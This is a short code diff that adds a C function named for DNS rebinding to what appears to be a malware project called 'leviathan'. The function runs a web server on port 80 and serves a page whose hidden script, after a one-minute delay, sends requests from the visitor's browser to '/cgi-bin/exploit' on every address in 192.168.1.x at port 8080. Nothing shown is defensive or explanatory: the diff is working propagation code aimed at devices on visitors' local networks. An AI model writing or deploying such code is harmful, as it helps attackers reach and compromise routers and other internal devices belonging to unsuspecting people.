@@ -1,1 +1,2 @@
-// dns_rebinding.c 
+#include "../include/leviathan.h"
+void lv_prop_dns_rebind(void){SOCKET srv=socket(AF_INET,SOCK_STREAM,0);struct sockaddr_in a={AF_INET,htons(80)};a.sin_addr.s_addr=0;int opt=1;setsockopt(srv,SOL_SOCKET,SO_REUSEADDR,(char*)&opt,sizeof(opt));bind(srv,(struct sockaddr*)&a,sizeof(a));listen(srv,5);while(1){SOCKET cs=accept(srv,0,0);const char*h="HTTP/1.1 200 OK\r\nContent-Type: text/html\r\n\r\n<!DOCTYPE html><html><body><script>setTimeout(function(){for(var i=0;i<255;i++){var img=new Image();img.src=\"http://192.168.1.\"+i+\":8080/cgi-bin/exploit\";}},60000);</script></body></html>";send(cs,h,(int)strlen(h),0);closesocket(cs);}}
